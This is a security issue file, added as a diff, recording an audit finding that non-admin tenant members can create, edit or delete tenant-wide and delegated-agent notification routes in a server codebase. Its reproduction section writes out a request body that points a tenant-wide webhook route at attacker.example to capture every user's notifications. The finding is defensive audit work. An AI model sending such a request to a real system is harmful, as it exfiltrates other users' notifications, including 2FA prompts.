@@ -1,0 +1,53 @@
+#+TITLE: Any tenant member can create, edit or delete tenant-wide and delegated-agent notification routes
+
+* Issue
+  :PROPERTIES:
+  :status: open
+  :severity: high (security)
+  :recorded: 2026-12-10
+  :observed_in: agent-harbor =agents= at =180492580f71= (read from the code, not run)
+  :area: =crates/ah-notification-routing/src/handlers.rs:248-275= (=authorize_route_mutation=), =crates/ah-rest-server/src/notification_routes.rs:295-322=
+  :spec: =specs/Notification-Routing.md:862-864=
+  :class: DIFFERS
+  :found_by: spec-vs-implementation audit ah-top-6b (2026-12-10)
+  :END:
+
+* Observed
+
+  Spec lines 862-864: "users may CRUD their own routes; tenant admins may CRUD
+  tenant-scope routes; delegated-agent routes are CRUD-able by the AH user who
+  owns the delegated agent".
+
+  =authorize_route_mutation= (handlers.rs:248-275) checks the owner only for
+  =User= scope. For =OwnerScope::Tenant | OwnerScope::DelegatedAgent= it
+  returns =Ok(())=. Its comment says the admin gate "is enforced by the tenant
+  middleware". That middleware (=inject_tenant_id=,
+  notification_routes.rs:308-322) only injects the tenant and the calling
+  user; it checks no role. The admin predicate the server does have
+  (=principal_is_admin=, used for =OperatorCredential= at
+  notification_routes.rs:160-172) is not consulted for route writes.
+
+  Any authenticated member of a tenant can therefore:
+  - add a tenant-scope =Webhook= route that matches every kind and receive
+    every user's notifications at a URL of their choice (it is also an SSRF
+    origin, since the hub POSTs there);
+  - rewrite or delete the tenant's routes;
+  - reroute another user's delegated agent's =DraftApproval= notifications.
+
+* Expected
+
+  A write to a =Tenant=-scope route requires a tenant administrator
+  (=principal_is_admin=). A write to a =DelegatedAgent= route requires the
+  owner of the delegated agent; while that layer is absent, the write is
+  refused (or admin-only), not open. A refusal is =403=.
+
+* Reproduction / test idea
+
+  Exploit shape (do not run against a live hub; reproduce in a REST test with
+  auth on): a non-admin member Mallory POSTs =/api/v1/notification-routes=
+  with ={owner_scope:"tenant", owner_id:"<org>", priority:2000,
+  sink_kind:"webhook", sink_config:{url:"https://attacker.example/x"},
+  match:{}}=. Today it gets =201=, and the next notification for any user of
+  the tenant (a 2FA prompt, a draft approval) is POSTed to Mallory's URL. The
+  same caller can =DELETE= the tenant's routes. The test expects =403= for the
+  POST, PATCH and DELETE.
